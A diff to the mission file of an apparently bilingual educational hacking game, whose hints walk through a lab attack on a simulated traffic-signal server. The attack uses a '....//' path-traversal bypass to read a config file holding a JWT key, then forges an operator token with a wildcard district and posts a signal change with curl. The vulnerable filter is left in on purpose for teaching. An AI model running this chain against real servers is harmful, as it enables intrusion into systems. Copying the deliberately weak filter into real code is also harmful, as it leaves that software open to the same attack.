@@ -1,3 +1,4 @@
+import { got, sent } from '../steps';
 import { badJson, bearer, setPhase } from '../common';
 import { json, notFound, readBody, text } from '../../net/http';
 import { resolve } from '../../net/files';
@@ -17,7 +18,7 @@ JWT_KEY=${SECRET}
 };
 
 /** West bank is everything left of the river: the first four junctions of each row. */
-const district = (id: string) => ((Number(id.slice(1)) - 1) % 7 < 4 ? 'west' : 'east');
+const district = (id: string) => ((Number(id.slice(2)) - 1) % 7 < 4 ? 'west' : 'east');
 
 export const night: Mission = {
   id: 'night',
@@ -30,25 +31,36 @@ export const night: Mission = {
   known: [
     { en: 'Leaflets: {{http://night.veresk.test/files?name=leaflet.txt}}', ru: 'Листовки: {{http://night.veresk.test/files?name=leaflet.txt}}' },
     { en: 'Visitor token: {{http://night.veresk.test/visitor}}', ru: 'Токен посетителя: {{http://night.veresk.test/visitor}}' },
-    { en: 'Signals: POST {{http://night.veresk.test/signals/J22}}', ru: 'Светофоры: POST {{http://night.veresk.test/signals/J22}}' },
+    { en: 'Signals: POST {{http://night.veresk.test/signals/M-22}}', ru: 'Светофоры: POST {{http://night.veresk.test/signals/M-22}}' },
   ],
   hints: [
     {
       en: 'Ask for a file that does not exist. The error shows where the server looks. Then try to climb out of that folder, and watch what happens to your ../',
       ru: 'Запроси файл, которого нет. Ошибка покажет, где сервер ищет. Потом попробуй выйти из этой папки и посмотри, что станет с твоими ../',
+      done: got(/cannot open \/srv\/app\/public/),
     },
     {
       en: 'The filter removes ../ once. What remains of {{....//}} after that? The app keeps its settings in {{config/app.env}}, next to public.',
       ru: 'Фильтр вырезает ../ один раз. Что останется после этого от {{....//}} ? Настройки приложения лежат в {{config/app.env}}, рядом с public.',
     },
     {
-      en: `{{curl "http://night.veresk.test/files?name=....//config/app.env"}} and then {{jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator","district":"*"}' KEY}}`,
-      ru: `{{curl "http://night.veresk.test/files?name=....//config/app.env"}} затем {{jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator","district":"*"}' КЛЮЧ}}`,
+      en: '{{curl "http://night.veresk.test/files?name=....//config/app.env"}}',
+      ru: '{{curl "http://night.veresk.test/files?name=....//config/app.env"}}',
+      done: got(/JWT_KEY=/),
+    },
+    {
+      en: `The settings hold the signing key and say which claims open both banks: {{T=$(jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator","district":"*"}' ${SECRET})}}`,
+      ru: `В настройках лежит ключ подписи и сказано, какие поля открывают оба берега: {{T=$(jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator","district":"*"}' ${SECRET})}}`,
+      done: sent(/^jwt sign .*operator/s),
+    },
+    {
+      en: `{{curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://night.veresk.test/signals/M-22}}`,
+      ru: `{{curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://night.veresk.test/signals/M-22}}`,
     },
   ],
-  route: ['W3', 'J22', 'J15', 'J08', 'J01', 'J02', 'J03', 'J04', 'J05', 'J12', 'J19', 'J26', 'J27', 'J28', 'E3'],
+  route: ['W3', 'M-22', 'M-15', 'M-08', 'M-01', 'M-02', 'M-03', 'M-04', 'M-05', 'M-12', 'M-19', 'M-26', 'M-27', 'M-28', 'E3'],
   from: { kind: 'petrol', name: { en: 'Petrol', ru: 'Заправка' } },
-  via: [{ after: 'J19', place: { kind: 'hotel', name: { en: 'Night porter', ru: 'Ночной портье' } } }],
+  via: [{ after: 'M-19', place: { kind: 'hotel', name: { en: 'Night porter', ru: 'Ночной портье' } } }],
   to: { kind: 'garage', name: { en: 'Hideout', ru: 'Убежище' } },
   seed: 98,
   lesson: {
@@ -98,7 +110,7 @@ return read(PUBLIC + name)`,
           const claims = { role: 'viewer', district: 'west' };
           return json(200, { token: signJwt({ alg: 'HS256', typ: 'JWT' }, claims, SECRET) });
         }
-        const m = /^\/signals\/(J\d\d)$/.exec(req.path);
+        const m = /^\/signals\/(M-\d\d)$/.exec(req.path);
         if (!m) return notFound();
         if (req.method !== 'POST') return json(405, { error: 'use POST {"phase": "NS" | "EW"}' });
         const token = decodeJwt(bearer(req.headers.authorization));
